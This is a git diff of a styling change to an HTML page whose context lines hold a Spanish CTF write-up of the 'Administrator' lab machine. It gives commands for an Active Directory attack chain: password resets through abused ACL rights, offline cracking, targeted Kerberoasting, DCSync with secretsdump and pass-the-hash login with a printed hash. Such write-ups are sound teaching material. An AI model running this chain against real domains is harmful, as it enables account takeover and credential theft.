@@ -65,7 +65,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -250,12 +250,12 @@ Contraseña: <code>ichliebedich</code>.</p>
 </h1>
 <p>Realizamos un escaneo de los puertos, encontrando varios puertos abiertos que nos indican que la máquina escaneada corre el sistema operativo <code>Windows</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.129.1.102 -oG allPorts
-</span></span></code></pre></div><img alt="Captura de Administrator Machine: Enumeración Nmap" width="274" height="445" decoding="async" src="/images/Pasted image 20260306133722.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Administrator Machine: Enumeración Nmap" width="274" height="445" decoding="async" src="/images/Pasted image 20260306133722.png">
 <p>Escaneando los servicios y las versiones que corren en los puertos encontrados anteriormente, tenemos lo siguiente</p>
 <p>En el resultado del escaneo, podemos ver que se encuentra el servicio <code>FTP</code> abierto, además podemos ver el nombre de dominio <code>administrator.htb</code></p>
-<img alt="Captura de Administrator Machine: Enumeración Nmap" width="1065" height="669" loading="lazy" decoding="async" src="/images/Pasted image 20260306134056.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración Nmap" width="1065" height="669" loading="lazy" decoding="async" src="/images/Pasted image 20260306134056.png">
 <p>Procederemos a agregarlo a nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Administrator Machine: Enumeración Nmap" width="407" height="57" loading="lazy" decoding="async" src="/images/Pasted image 20260306134729.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración Nmap" width="407" height="57" loading="lazy" decoding="async" src="/images/Pasted image 20260306134729.png">
 <h1 id="enumeración-smb">
   Enumeración SMB
   <a class="heading-link" href="#enumeraci%c3%b3n-smb">
@@ -266,11 +266,11 @@ Contraseña: <code>ichliebedich</code>.</p>
 <p>Primeramente probamos las credenciales proporcionadas inicialmente, para confirmar que estas sean válidas</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb administrator.htb -u <span style="color:#a5d6ff">&#39;Olivia&#39;</span> -p <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span>
 </span></span></code></pre></div><p>y tenemos como resultado que el dominio acepta las credenciales</p>
-<img alt="Captura de Administrator Machine: Enumeración SMB" width="1268" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260306135315.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración SMB" width="1268" height="85" loading="lazy" decoding="async" src="/images/Pasted image 20260306135315.png">
 <p>Ahora revisamos si nuestro usuario tiene acceso a algún recurso compartido por <code>SMB</code>.</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb administrator.htb -u <span style="color:#a5d6ff">&#39;Olivia&#39;</span> -p <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span> --shares
 </span></span></code></pre></div><p>Encontrando que tenemos acceso de lectura en <code>IPC$</code>, <code>NETLOGON</code> y <code>SYSVOL</code></p>
-<img alt="Captura de Administrator Machine: Enumeración SMB" width="1270" height="214" loading="lazy" decoding="async" src="/images/Pasted image 20260306135429.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración SMB" width="1270" height="214" loading="lazy" decoding="async" src="/images/Pasted image 20260306135429.png">
 <p>Dentro de estos directorios no encontramos nada interesante</p>
 <h1 id="enumeración-ldap">
   Enumeración LDAP
@@ -282,7 +282,7 @@ Contraseña: <code>ichliebedich</code>.</p>
 <p>Como tenemos credenciales válidas, haremos una enumeración de usuarios con <code>ldapsearch</code>, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ldapsearch -x -H ldap://10.129.1.102 -D <span style="color:#a5d6ff">&#39;administrator\Olivia&#39;</span> -w <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span> -b <span style="color:#a5d6ff">&#34;DC=administrator,DC=htb&#34;</span> | grep <span style="color:#a5d6ff">&#34;userPrincipalName&#34;</span>
 </span></span></code></pre></div><p>Encontrando que en el dominio existen los siguientes usuarios</p>
-<img alt="Captura de Administrator Machine: Enumeración LDAP" width="1131" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260306140126.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Enumeración LDAP" width="1131" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260306140126.png">
 <p>Para quedarnos solo con los usuarios y guardarlo en un archivo de texto tenemos el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ldapsearch -x -H ldap://10.129.1.102 -D <span style="color:#a5d6ff">&#39;administrator\Olivia&#39;</span> -w <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span> -b <span style="color:#a5d6ff">&#34;DC=administrator,DC=htb&#34;</span> | grep <span style="color:#a5d6ff">&#34;userPrincipalName&#34;</span> | awk <span style="color:#a5d6ff">&#39;{print $2}&#39;</span> | cut -d <span style="color:#a5d6ff">&#39;@&#39;</span> -f1 &gt;&gt; users
 </span></span></code></pre></div><h1 id="enumeración-de-active-directory">
@@ -302,15 +302,15 @@ Contraseña: <code>ichliebedich</code>.</p>
 </h2>
 <p>Como tenemos credenciales de un usuario válido en el dominio, utilizaremos <code>bloodhound-python</code>, para recolectar información en un zip, de la siguiente manera</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodhound-python -u <span style="color:#a5d6ff">&#39;Olivia&#39;</span> -p <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span> -d administrator.htb -ns 10.129.1.193 -c All --zip
-</span></span></code></pre></div><img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1385" height="361" loading="lazy" decoding="async" src="/images/Pasted image 20260306231735.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1385" height="361" loading="lazy" decoding="async" src="/images/Pasted image 20260306231735.png">
 <p>Al utilizar por primera vez el comando, nos mostrará que intenta hacer resolución de dominio a <code>dc.administrator.htb</code>,  por tanto deberemos agregar ese subdominio a nuestro <code>/etc/host</code></p>
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="449" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260306231746.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="449" height="65" loading="lazy" decoding="async" src="/images/Pasted image 20260306231746.png">
 <p>y posteriormente al volver a utilizar el comando anterior, nos mostrará un error por el desfase horario entre nuestra máquina atacante y el AD</p>
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1135" height="354" loading="lazy" decoding="async" src="/images/Pasted image 20260306231839.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1135" height="354" loading="lazy" decoding="async" src="/images/Pasted image 20260306231839.png">
 <p>Para solucionar esto utilizaremos <code>faketime</code> y  <code>ntpdate</code> de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>faketime <span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">$(</span>ntpdate -q 10.129.1.193 | cut -d <span style="color:#a5d6ff">&#39; &#39;</span> -f 1,2<span style="color:#ff7b72">)</span><span style="color:#a5d6ff">&#34;</span> bloodhound-python -u <span style="color:#a5d6ff">&#39;Olivia&#39;</span> -p <span style="color:#a5d6ff">&#39;ichliebedich&#39;</span> -d administrator.htb -ns 10.129.1.193 -c All --zip
 </span></span></code></pre></div><p>Así obtenemos nuestro archivo <code>.zip</code> que deberemos cargar en <code>Bloodhound</code></p>
-<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1302" height="442" loading="lazy" decoding="async" src="/images/Pasted image 20260306232034.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Recolectar datos .zip" width="1302" height="442" loading="lazy" decoding="async" src="/images/Pasted image 20260306232034.png">
 <h2 id="preparar-docker-con-bloodhound">
   Preparar docker con Bloodhound
   <a class="heading-link" href="#preparar-docker-con-bloodhound">
@@ -324,14 +324,14 @@ Contraseña: <code>ichliebedich</code>.</p>
 </span></span></code></pre></div><p>Una vez descargada deberemos iniciar el contenedor con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>docker-compose up -d
 </span></span></code></pre></div><p>Posteriormente accedemos desde nuestro navegador a <code>localhost:8080</code> y se nos abrirá la interaz de <code>Bloodhound</code></p>
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1110" height="851" loading="lazy" decoding="async" src="/images/Pasted image 20260306232542.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1110" height="851" loading="lazy" decoding="async" src="/images/Pasted image 20260306232542.png">
 <p>En el apartado de correo pondremos <code>admin</code>, y para obtener la contraseña habrá que leer los logs de nuestro contenedor con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>docker-compose logs
-</span></span></code></pre></div><img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1003" height="327" loading="lazy" decoding="async" src="/images/Pasted image 20260306232632.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1003" height="327" loading="lazy" decoding="async" src="/images/Pasted image 20260306232632.png">
 <p>En este apartado deberemos subir el <code>.zip</code> que obtuvimos anteriormente</p>
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="726" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20260306232728.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="726" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20260306232728.png">
 <p>y luego vamos a <code>Administration</code>, y esperamos hasta que aparezca <code>Complete</code></p>
-<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1376" height="488" loading="lazy" decoding="async" src="/images/Pasted image 20260306232824.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Preparar docker con Bloodhound" width="1376" height="488" loading="lazy" decoding="async" src="/images/Pasted image 20260306232824.png">
 <h1 id="movimiento-lateral-via-bloodhound">
   Movimiento lateral via Bloodhound
   <a class="heading-link" href="#movimiento-lateral-via-bloodhound">
@@ -341,27 +341,27 @@ Contraseña: <code>ichliebedich</code>.</p>
 </h1>
 <p>Como bien sabemos, tenemos las credenciales del usuario <code>Olivia</code> por tanto veremos las propiedades y los permisos que tiene este usuario</p>
 <p>Vemos que <code>Olivia</code> tiene permisos <code>GenericAll</code> sobre <code>Michael</code>, lo que permite control total sobre este usuario</p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1178" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20260307013418.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1178" height="325" loading="lazy" decoding="async" src="/images/Pasted image 20260307013418.png">
 <p>Lo que haremos será restablecer la contraseña de <code>Michael</code> a <code>newP@ssword2022</code> de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>net rpc password <span style="color:#a5d6ff">&#34;Michael&#34;</span> <span style="color:#a5d6ff">&#34;newP@ssword2022&#34;</span> -U <span style="color:#a5d6ff">&#34;administrator.htb&#34;</span>/<span style="color:#a5d6ff">&#34;Olivia&#34;</span>%<span style="color:#a5d6ff">&#34;ichliebedich&#34;</span> -S <span style="color:#a5d6ff">&#34;administrator.htb&#34;</span>
 </span></span></code></pre></div><p>Vemos que no nos aparece ningún mensaje</p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="957" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260307013601.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="957" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260307013601.png">
 <p>Para comprobar si el cambio de contraseña se realizó correctamente, podemos aprovecharnos del protocolo SMB con <code>netexec</code>, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netexec smb administrator.htb -u <span style="color:#a5d6ff">&#39;Michael&#39;</span> -p <span style="color:#a5d6ff">&#39;newP@ssword2022&#39;</span>
 </span></span></code></pre></div><p>y vemos que la contraseña de <code>Michael</code> se cambió exitosamente</p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1272" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20260307013711.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1272" height="84" loading="lazy" decoding="async" src="/images/Pasted image 20260307013711.png">
 <p>Viendo los permisos de <code>Michael</code>, vemos que tiene permisos <code>ForceChangePassword</code> sobre <code>Benjamin</code>, por lo tanto podemos cambiar la contraseña de <code>Benjamin</code> al igual como lo hicimos con <code>Michael</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>net rpc password <span style="color:#a5d6ff">&#34;Benjamin&#34;</span> <span style="color:#a5d6ff">&#34;newP@ssword2022&#34;</span> -U <span style="color:#a5d6ff">&#34;administrator.htb&#34;</span>/<span style="color:#a5d6ff">&#34;Michael&#34;</span>%<span style="color:#a5d6ff">&#34;newP@ssword2022&#34;</span> -S <span style="color:#a5d6ff">&#34;administrator.htb&#34;</span>
 </span></span></code></pre></div><p>y vemos que se ha cambiado correctamente</p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1274" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20260307014029.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1274" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20260307014029.png">
 <p>En cuanto al usuario <code>Benjamin</code>, no tiene permisos sobre ningún otro usuario, pero este es miembro del grupo <code>SHARE MODERATORS</code></p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1117" height="256" loading="lazy" decoding="async" src="/images/Pasted image 20260307014123.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1117" height="256" loading="lazy" decoding="async" src="/images/Pasted image 20260307014123.png">
 <p>Probaremos ver si tiene acceso a algún recurso compartido extra por <code>SMB</code>, a lo cual no vemos nada adicional a lo que podíamos ver con los demás usuarios</p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1284" height="216" loading="lazy" decoding="async" src="/images/Pasted image 20260307014234.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="1284" height="216" loading="lazy" decoding="async" src="/images/Pasted image 20260307014234.png">
 <p>Entonces iniciaremos sesión por el protocolo <code>FTP</code> para ver si hay algo interesante con sus credenciales</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp administrator.htb
 </span></span></code></pre></div><p>Y encontramos un archivo llamado <code>Backup.psafe3</code></p>
-<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="437" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20260307014405.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Movimiento lateral via Bloodhound" width="437" height="328" loading="lazy" decoding="async" src="/images/Pasted image 20260307014405.png">
 <h1 id="fuerza-bruta-a-password-safe">
   Fuerza bruta a Password safe
   <a class="heading-link" href="#fuerza-bruta-a-password-safe">
@@ -371,24 +371,24 @@ Contraseña: <code>ichliebedich</code>.</p>
 </h1>
 <p>Buscando información sobre el archivo <code>.psafe3</code>, este es una base de datos de <code>Password safe</code>, un gestor de contraseñas offline.</p>
 <p>Si hacemos un <code>file</code>, nos dice lo mismo</p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="416" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260307014742.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="416" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260307014742.png">
 <p>Por tanto utilizaremos la herramienta <code>pwsafe2john</code> para obtener el hash y posteriormente poder crackearlo con  <code>john</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pwsafe2john Backup.psafe3 &gt; hash.txt
 </span></span></code></pre></div><p>Ahora utilizamos <code>john</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john hash.txt --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt
 </span></span></code></pre></div><p>Encontrando la contraseña del gestor <code>tekieromucho</code></p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="765" height="240" loading="lazy" decoding="async" src="/images/Pasted image 20260307014929.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="765" height="240" loading="lazy" decoding="async" src="/images/Pasted image 20260307014929.png">
 <p>Abrimos el archivo con el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pwsafe Backup.psafe3
 </span></span></code></pre></div><p>Y utilizamos la contraseña obtenida con el ataque de fuerza bruta</p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="710" height="490" loading="lazy" decoding="async" src="/images/Pasted image 20260307015014.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="710" height="490" loading="lazy" decoding="async" src="/images/Pasted image 20260307015014.png">
 <p>Encontramos las contraseñas de tres usuarios, que sabemos que forman parte del dominio.</p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="405" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015039.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="405" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015039.png">
 <p>Viendo por los permisos que tiene cada usuario, el más relevante es <code>Emily</code>, ya que tiene permisos <code>GenericWrite</code> sobre <code>Ethan</code></p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="799" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260307015215.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="799" height="159" loading="lazy" decoding="async" src="/images/Pasted image 20260307015215.png">
 <p>Por tanto tomamos su contraseña <code>UXLCI5iETUsIBoFVTj8yQFKoHjXmb</code></p>
 <p>y tenemos lo siguiente</p>
-<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="415" height="81" loading="lazy" decoding="async" src="/images/Pasted image 20260307015248.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Fuerza bruta a Password safe" width="415" height="81" loading="lazy" decoding="async" src="/images/Pasted image 20260307015248.png">
 <h1 id="kerberoast-attack">
   Kerberoast attack
   <a class="heading-link" href="#kerberoast-attack">
@@ -397,17 +397,17 @@ Contraseña: <code>ichliebedich</code>.</p>
   </a>
 </h1>
 <p>Como tenemos las credenciales de <code>Emily</code>, podemos hacer un Targeted kerberoast attack hacia <code>Ethan</code>, como dice en <code>Bloodhound</code></p>
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="387" height="324" loading="lazy" decoding="async" src="/images/Pasted image 20260307015724.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="387" height="324" loading="lazy" decoding="async" src="/images/Pasted image 20260307015724.png">
 <p>Para ello descargaremos el siguiente script <code>targetedKerberoast.py</code> de <a href="https://github.com/ShutdownRepo/targetedKerberoast"  class="external-link" target="_blank" rel="noopener">https://github.com/ShutdownRepo/targetedKerberoast</a></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget https://raw.githubusercontent.com/ShutdownRepo/targetedKerberoast/refs/heads/main/targetedKerberoast.py
 </span></span></code></pre></div><p>el comando que utilizaremos es el siguiente, para evitar problemas con la sincronización horaria utilizaremos <code>faketime</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>faketime <span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">$(</span>ntpdate -q 10.129.1.193 | cut -d <span style="color:#a5d6ff">&#39; &#39;</span> -f 1,2<span style="color:#ff7b72">)</span><span style="color:#a5d6ff">&#34;</span> python3 targetedKerberoast.py -v -d administrator.htb -u emily -p <span style="color:#a5d6ff">&#39;UXLCI5iETUsIBoFVTj8yQFKoHjXmb&#39;</span>
 </span></span></code></pre></div><p>y obtenemos el TGS de ethan, que podemos crackearlo de  forma offline con <code>john</code></p>
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="1897" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015910.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="1897" height="296" loading="lazy" decoding="async" src="/images/Pasted image 20260307015910.png">
 <p>creamos un archivo con el contenido obtenido, y procedemos a crackearlo con <code>john</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john ethan-hash --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt
 </span></span></code></pre></div><p>Obteniendo la contraseña de <code>Ethan : limpbizkit</code></p>
-<img alt="Captura de Administrator Machine: Kerberoast attack" width="807" height="174" loading="lazy" decoding="async" src="/images/Pasted image 20260307020047.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Kerberoast attack" width="807" height="174" loading="lazy" decoding="async" src="/images/Pasted image 20260307020047.png">
 <h1 id="escalada-de-privilegios-via-dcsync">
   Escalada de privilegios via DCSync
   <a class="heading-link" href="#escalada-de-privilegios-via-dcsync">
@@ -416,18 +416,18 @@ Contraseña: <code>ichliebedich</code>.</p>
   </a>
 </h1>
 <p>Ahora como <code>Ethan</code> tenemos los siguiente permisos</p>
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1043" height="322" loading="lazy" decoding="async" src="/images/Pasted image 20260307020113.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1043" height="322" loading="lazy" decoding="async" src="/images/Pasted image 20260307020113.png">
 <p>Los permisos críticos son <code>GetChanges</code>, <code>GetChangesAll</code> y <code>GetChangesInFilteredSet</code>. Tener ambos nos permite realizar un <code>DCSync</code>, lo que nos dará acceso a los hashes NTLM de los usuarios del dominio &gt; lo que nos permitirá autenticarnos en la red mediante la técnica <code>Pass-the-Hash</code>.</p>
 <p>Para ello utilizaremos la herramienta <code>Impacket</code>, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>impacket-secretsdump <span style="color:#a5d6ff">&#39;administrator.htb&#39;</span>/<span style="color:#a5d6ff">&#39;Ethan&#39;</span>:<span style="color:#a5d6ff">&#39;limpbizkit&#39;</span>@<span style="color:#a5d6ff">&#39;dc.administrator.htb&#39;</span>
 </span></span></code></pre></div><p>Con esto obtenemos el hash NTLM de todos los usuarios</p>
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="826" height="186" loading="lazy" decoding="async" src="/images/Pasted image 20260307021021.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="826" height="186" loading="lazy" decoding="async" src="/images/Pasted image 20260307021021.png">
 <p>Ahora con el hash NTLM de <code>administrator</code> podemos hacer PASS-THE-HASH</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm -i 10.129.1.193 -u Administrator -H 3dc553ce4b9fd20bd016e098d2d2fd2e
 </span></span></code></pre></div><p>y nos conectamos a la máquina víctima como <code>administrator</code></p>
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1055" height="221" loading="lazy" decoding="async" src="/images/Pasted image 20260307021146.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="1055" height="221" loading="lazy" decoding="async" src="/images/Pasted image 20260307021146.png">
 <p>Ahora podemos obtener la flag de <code>user.txt</code> y de <code>root.txt</code></p>
-<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="746" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260307021356.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Administrator Machine: Escalada de privilegios via DCSync" width="746" height="82" loading="lazy" decoding="async" src="/images/Pasted image 20260307021356.png">
 
       </div>
 
